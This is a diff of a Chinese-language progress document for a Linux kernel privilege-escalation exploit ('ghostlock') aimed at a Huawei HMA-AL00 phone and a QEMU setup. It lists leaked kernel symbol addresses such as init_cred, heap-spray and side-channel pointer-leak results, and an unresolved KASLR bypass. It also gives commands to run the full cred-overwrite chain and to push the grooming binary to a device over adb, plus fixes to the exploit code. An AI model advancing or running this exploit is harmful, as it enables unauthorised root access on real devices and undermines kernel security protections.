@@ -74,41 +74,52 @@ groom CPU 上冻结 → 预填 13 次 push → 1 次 push 触发 `unfreeze_parti
 
 ---
 
-## 四、真机上已经打通的部分（2026-12-12）
+## 四、真机上已完成（逐条可对日志）
 
-| 项 | 证据 |
-|---|---|
-| 固件与设备一致 | 设备 `ro.build.description` = `HMA-AL00-user 104.0.0 HUAWEIHMA-AL00 121-CHN-LGRP1`；`update_full_base.zip` 的 `VERSION.mbn` 同为 104.0.0.121；解出的内核对 `/proc/version` **逐字节相同**（`work/ota/NOTES.md`） |
-| 设备内核符号表 | `scripts/kallsyms-extract.py` 从 `Image-hma` 解出 **205184 个符号**（`work/ota/Image-hma.kallsyms`），六个必需符号见 `work/ota/syms-hma.txt` |
-| 载体 | `ioctl(/dev/hwlog_exception, 0xad01, 1288B)` 返回 0（SELinux 按 ioctlcmd 放行） |
-| KernelSnitch（拿 mm） | 判据改为"相对下降 ≥4 倍"后在真机上多次成功：`mm=0xfffffff02e3b0000`、`0xffffffeff6bede80`、`0xffffffefd8e28380`、`0xffffffeff058e580`（`work/logs/dev-groom-r2..r9.log`） |
-| groom 机制 | 冻结、放空、窗口内 spray 的代码路径在真机上全部执行到（`dev-groom-r9`） |
+| 结论 | 证据文件 | 关键行 |
+|---|---|---|
+| 固件与设备同源 | `work/ota/NOTES.md` | 设备 `ro.build.description` = `HMA-AL00-user 104.0.0 HUAWEIHMA-AL00 121-CHN-LGRP1`；包内 `VERSION.mbn` = `HMA-LGRP1-CHN 104.0.0.121`；内核 banner 与 `/proc/version` 逐字节相同 |
+| 205184 个符号 | `work/ota/Image-hma.kallsyms` | `_text` `0xffffff8008080000`、`init_cred` `0xffffff800b3d4060`、`random_table` `0xffffff800b662220`、`hkip_uid_root_bits` `0xffffff800ba71000`、`hkip_gid_root_bits` `0xffffff800ba72000`、`empty_zero_page` `0xffffff800b873000` |
+| 载体可用 | 早期实测 | `ioctl(/dev/hwlog_exception, 0xad01, 1288B)` → 0 |
+| 侧信道能拿 mm（不稳定） | `work/logs/dev-groom-r*.log`、`dev-full-r1.log`、`dev-probe-r1.log` | 共 17 条 `MM_LEAKED`；健康时 pile 41x，噪时 3~4x 直接 abort |
+| setxattr 在真机不可用 | `dev-groom-r9/r10` | `tight spray: xattr=0` |
+| order-3 spray 可用（AF_UNIX） | `dev-groom-r10`、`dev-full-r1` | `tight spray: af_unix=512 (order-3 datagrams)` |
+| 链接时地址直接使用 → 内核 panic | `dev-full-r1.log` + 设备 uptime 归零 | 写阶段停在 `W WAIT_REQUEUE_PI` 之后，设备重启 |
 
-## 五、未交付：真机剩余两个硬点
+## 五、未交付：真机剩余三项
 
-1. **order-3 spray 在真机不可用**。`mount(tmpfs)` 被拒（errno=13），退回
-   `/data/local/tmp/glx` 后 `setxattr` 仍全失败（`tight spray: xattr=0`，SELinux
-   禁止 shell 域写 xattr）。要拿到 32 KiB 的 order-3 分配只剩 AF_UNIX 大报文：
-   `SPRAY_BYTES` 需从 3776（+320 = 4096，order-0）提到 ~32448，并解决 socket
-   缓冲容量与页内 headroom 偏移。
-2. **slide 未知**。设备 `CONFIG_RANDOMIZE_BASE=y`，`/proc/cmdline`、`/dev/device-tree`、
-   pstore、buddyinfo 全部被拒，无法确认是否 `nokaslr`。若随机化生效，需要移植
-   HLK 的"捕获真实 task 指针 + 优先级 oracle"（`refs/ghostlock-hlk-al00/exploit/ghost1.c`）。
-
-这两件都是"移植 + 调参 + 多轮真机验证"的量级，在本目标窗口内未收敛。
+1. **侧信道稳定化**：手机负载导致 pile 比值在 3x~41x 之间波动，判据要求 15x，
+   失败即整轮作废。可加"低比值也继续、用更多约束"或多轮重试。
+2. **回收是否命中未验证**：order-3 报文已能发（512 个），但没有读回手段确认
+   它们抢到了刚丢弃的 32 KiB。AF_UNIX 报文可用 `recv(MSG_PEEK)` 读回，
+   这正是 HLK 的"捕获 owner"手法，可同时解决验证与 task 指针获取。
+3. **slide**：`dev-full-r1` 用链接时地址直接写导致 panic，与 KASLR 生效一致；
+   `/proc/cmdline`、device-tree、pstore、buddyinfo 全部被拒，无法确认 `nokaslr`。
 
 ## 六、复现
 
 ```bash
 bash scripts/check-docs.sh
 
-# QEMU 全链（约 20~25 分钟；spray 命中率约 2/3，连续三次成功记录见 work/logs/gl-cred-r3[567].log）
+# QEMU 全链：4 次成功（r35/r36/r37/r38），每次约 20~25 分钟
 TIMEOUT=1200 bash scripts/run-exploit.sh exploit/build/ghostlock-cred gl-cred-rN 1200 \
      0xffffffc000000000,0xffffffc080000000
 grep -a "PROOF:" work/logs/gl-cred-rN.log
 
-# 设备：只做 groom、不做指针写
+# 设备：groom（无指针写，不会重启）
 adb push exploit/build/ghostlock-groomonly /data/local/tmp/gl-groomonly
 adb push work/ota/syms-hma.txt /data/local/tmp/syms.txt
 adb shell 'cd /data/local/tmp && ./gl-groomonly 0xffffffc000000000 0xffffffc080000000'
 ```
+
+## 七、这轮修掉的实现 bug（都有日志对应）
+
+- `held_count==0` 时 `kill_processes(held, held_count-1)` 传入 `SIZE_MAX` →
+  SIGSEGV（`dev-probe-r1.log` 里 `KernelSnitch failed` 之后紧跟 `Segmentation fault`）；
+- `mount("tmpfs")` 被拒后整条 xattr 路径失效 → 改为回退到已有目录，并在
+  `xattr=0` 时改发 AF_UNIX 大报文；
+- 放空+spray 的代码段被 `if (dw && dw_base >= 0)` 挡住（`dw` 来自 slab 计数，
+  真机没有）→ `GL_FIXED_GEOM` 下无条件执行；
+- 侧信道"变快"判据用绝对阈值（手机底噪 ~1µs，781ns 永远不满足）→ 改为
+  "相对下降 ≥4 倍"；
+- `clock_gettime` 偶发返回 0 使空桶基线为 0 → 多次采样直到非零。
